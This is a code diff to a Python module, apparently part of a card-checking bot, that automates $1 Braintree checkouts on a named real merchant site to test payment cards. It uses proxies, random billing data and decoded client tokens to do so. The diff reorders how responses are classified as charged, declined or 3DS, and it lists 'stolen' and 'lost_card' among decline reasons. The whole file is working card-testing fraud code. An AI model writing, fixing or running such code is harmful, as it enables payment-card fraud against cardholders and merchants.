@@ -1,6 +1,5 @@
 """braintree_engine.py — بوابة Braintree (vitabase.com) للبوت.
-مدمج مع helpers (لا يحتاج ملف مساعد).
-ترجع dict موحد: {status, card, message, elapsed, proxy, site}
+مدمج مع helpers + إصلاح تصنيف CHARGED/DECLINED.
 """
 import asyncio
 import base64
@@ -55,6 +54,7 @@ DECLINED_KEYWORDS = [
     "declined", "insufficient", "do not honor", "card_declined",
     "invalid", "incorrect", "expired", "fraud", "generic_decline",
     "pickup_card", "restricted_card", "transaction_not_allowed",
+    "cvv", "stolen", "lost_card",
 ]
 ERROR_KEYWORDS = [
     "error", "exception", "timeout", "failed", "unavailable",
@@ -76,25 +76,36 @@ def _clean_msg(msg, limit=120):
 
 def classify_gate_response(text, status_hint="", code_hint=""):
     """يرجع (status, message, code).
-    status: charged | approved | declined | error | 3ds
+    ترتيب صحيح: 3DS → declined → error → charged
     """
     if not text:
         return "declined", "Declined", "empty"
     low = text.lower()
+
+    # 1) 3DS أولاً
     for kw in THREE_DS_KEYWORDS:
         if kw in low:
             return "3ds", _clean_msg(text), "3ds_required"
-    for kw in CHARGED_KEYWORDS:
-        if kw in low:
-            return "charged", _clean_msg(text), "charged"
+
+    # 2) Declined قبل charged (مهم!)
     for kw in DECLINED_KEYWORDS:
         if kw in low:
             return "declined", _clean_msg(text), "declined"
+
+    # 3) Error
     for kw in ERROR_KEYWORDS:
         if kw in low:
             return "error", _clean_msg(text), "gateway_error"
+
+    # 4) Charged أخيراً
+    for kw in CHARGED_KEYWORDS:
+        if kw in low:
+            return "charged", _clean_msg(text), "charged"
+
+    # 5) status_hint
     if status_hint == "charged":
         return "charged", _clean_msg(text), "charged"
+
     return "declined", _clean_msg(text), "unknown"
 
 
@@ -127,6 +138,7 @@ def _rand_billing():
 
 
 def _classify_checkout(result, http_status):
+    """تصنيف رد Braintree — مع أولوية declined على charged."""
     if http_status >= 500:
         return "error", f"upstream_{http_status}", "upstream_5xx"
     if not isinstance(result, dict):
@@ -136,7 +148,32 @@ def _classify_checkout(result, http_status):
         return "error", "checkout_timeout", "timeout"
 
     order = result.get("order") if isinstance(result.get("order"), dict) else {}
-    hint = ""
+
+    err = result.get("error")
+    if isinstance(err, dict):
+        err_text = str(err.get("message") or err.get("description") or err.get("code") or "")
+    else:
+        err_text = str(err or "")
+
+    msg_field = str(result.get("message") or result.get("msg") or "")
+
+    # ✅ 1) إذا خطأ → declined (قبل أي شيء آخر)
+    if err_text:
+        combined = (err_text + " " + msg_field).lower()
+        if any(k in combined for k in DECLINED_KEYWORDS):
+            return "declined", _clean_msg(err_text or msg_field), "declined"
+        if any(k in combined for k in ERROR_KEYWORDS):
+            return "error", _clean_msg(err_text), "gateway_error"
+        # خطأ بدون كلمات مفتاحية
+        return "declined", _clean_msg(err_text), "declined"
+
+    # ✅ 2) إذا message يحتوي declined → declined
+    if msg_field:
+        low_msg = msg_field.lower()
+        if any(k in low_msg for k in DECLINED_KEYWORDS):
+            return "declined", _clean_msg(msg_field), "declined"
+
+    # ✅ 3) الآن فقط: success حقيقي → charged
     if (
         result.get("success") is True
         or result.get("status") in ("success", "completed", "processing", "paid")
@@ -145,25 +182,13 @@ def _classify_checkout(result, http_status):
         or result.get("payment_status") in ("paid", "completed", "success")
     ):
         oid = str(result.get("order_id") or order.get("id") or "")
-        hint = f"order success payment successful charged {oid}"
-
-    err = result.get("error")
-    if isinstance(err, dict):
-        err_text = str(err.get("message") or err.get("description") or err.get("code") or "")
-    else:
-        err_text = str(err or "")
-
-    blob = json.dumps(result, default=str)
-    text = f"{hint} {err_text} {result.get('message', '')} {result.get('msg', '')} {blob}"
-    status, msg, code = classify_gate_response(text, status_hint="charged" if hint else "", code_hint="")
-
-    if any(k in text.lower() for k in ("captcha", "recaptcha")):
-        return "error", _clean_msg(msg or "captcha"), "captcha_required"
-
-    if status == "charged":
-        oid = str(result.get("order_id") or order.get("id") or "")
-        display = f"Charged $1 ({oid})" if oid else (msg or "Charged $1")
+        display = f"Charged $1 ({oid})" if oid else "Charged $1"
         return "charged", _clean_msg(display), "charged"
+
+    # ✅ 4) fallback
+    blob = json.dumps(result, default=str)
+    text = f"{msg_field} {blob}"
+    status, msg, code = classify_gate_response(text, status_hint="", code_hint="")
     return status, _clean_msg(msg), code
 
 
@@ -175,7 +200,6 @@ def mask(card):
 
 
 def parse_card(raw):
-    """يقبل كل التنسيقات ويرجع dict {cc, mm, yy, cvv} أو None."""
     if not raw:
         return None
     s = str(raw).strip()
@@ -213,8 +237,6 @@ def parse_card(raw):
 # BraintreeChecker
 # ═══════════════════════════════════════════════════════════════
 class BraintreeChecker:
-    """واجهة async موحدة مع engine.ShopifyChecker."""
-
     async def check(self, cc, mm, yy, cvv, proxy=None, log=None):
         try:
             return await asyncio.wait_for(
@@ -294,7 +316,7 @@ class BraintreeChecker:
             create_data = create_resp.json() if create_resp.text else {}
             cart_token = create_data.get("cart_token") or (create_data.get("data") or {}).get("cart_token")
             if not cart_token:
-                result["message"] = "فشل إنشاء السلة (no_cart_token)"
+                result["message"] = "فشل إنشاء السلة"
                 result["elapsed"] = int(time.perf_counter() - t0)
                 return result
 
@@ -321,7 +343,7 @@ class BraintreeChecker:
                 timeout=HTTP_TIMEOUT,
             )
             if bt_resp.status_code != 200:
-                result["message"] = f"فشل Braintree token: HTTP {bt_resp.status_code}"
+                result["message"] = f"فشل Braintree token"
                 result["elapsed"] = int(time.perf_counter() - t0)
                 return result
             bt_data = bt_resp.json()
@@ -339,7 +361,7 @@ class BraintreeChecker:
                 decoded = json.loads(base64.b64decode(client_token))
                 auth_fingerprint = decoded.get("authorizationFingerprint")
             except Exception as e:
-                result["message"] = f"فشل فك Braintree token: {type(e).__name__}"
+                result["message"] = f"فشل فك token: {type(e).__name__}"
                 result["elapsed"] = int(time.perf_counter() - t0)
                 return result
             if not auth_fingerprint:
@@ -428,6 +450,11 @@ class BraintreeChecker:
                 co_json = {"message": (co_resp.text or "")[:200]}
 
             status, msg, code = _classify_checkout(co_json, co_resp.status_code)
+
+            # ✅ تحقق نهائي: إذا message فيه declined → declined
+            if msg and any(k in msg.lower() for k in DECLINED_KEYWORDS):
+                status = "declined"
+
             result["status"] = status.upper()
             result["message"] = msg
             if status == "charged":
